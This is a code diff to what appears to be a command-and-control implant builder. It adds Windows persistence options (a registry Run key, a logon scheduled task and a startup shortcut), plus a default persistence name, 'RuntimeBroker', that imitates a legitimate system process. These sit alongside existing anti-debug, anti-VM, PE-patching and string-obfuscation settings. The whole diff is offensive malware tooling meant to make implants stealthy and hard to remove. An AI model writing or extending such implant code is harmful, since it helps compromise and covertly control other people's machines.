@@ -295,6 +295,13 @@ async def inject_preface(config, dest):
     await run_in_thread(inject_preface_sync, config, dest)
 
 
+def safe_persist_name(value) -> str:
+    # Builds a safe persistence identifier for registry, task and shortcut names
+    raw = str(value or "").strip()
+    clean = "".join(ch for ch in raw if ch.isalnum() or ch in "_.- ")[:64].strip()
+    return clean or "RuntimeBroker"
+
+
 async def replace(tmp_path, config, tag, implant_base="stageless"):
     # Patches the source with the implant config
     global tmpdir
@@ -361,6 +368,14 @@ async def replace(tmp_path, config, tag, implant_base="stageless"):
     await save_aes_implant(tag, aes_key)
 
     body_map = body_content_map(config)
+
+    fmt = str(config.get("format", "exe")).strip().lower()
+    persistence_mode = "off"
+    if fmt == "exe":
+        raw_mode = str(config.get("persistence", "off")).strip().lower()
+        if raw_mode in ("runkey_hkcu", "schtask_logon", "startup_lnk", "all"):
+            persistence_mode = raw_mode
+
     reps = {
         "<channel>": str(config.get("protocol", "http")),
         "<hostTag>": str(config.get("host_tag", "")),
@@ -375,6 +390,8 @@ async def replace(tmp_path, config, tag, implant_base="stageless"):
         "<peHeadersPatch>": str(config.get("pe_headers_patch", "off")),
         "<antiDebug>": str(config.get("anti_debug", "on")),
         "<antiVm>": str(config.get("anti_vm", "off")),
+        "<persistence>": persistence_mode,
+        "<persistName>": safe_persist_name(config.get("persist_name")),
         "<obfuscationType>": str(config.get("string_obfuscation", "xor")),
         "867530901": str(beacon_sec * 1000 if loader else beacon_sec),
         "867530903": str(beacon_sec),
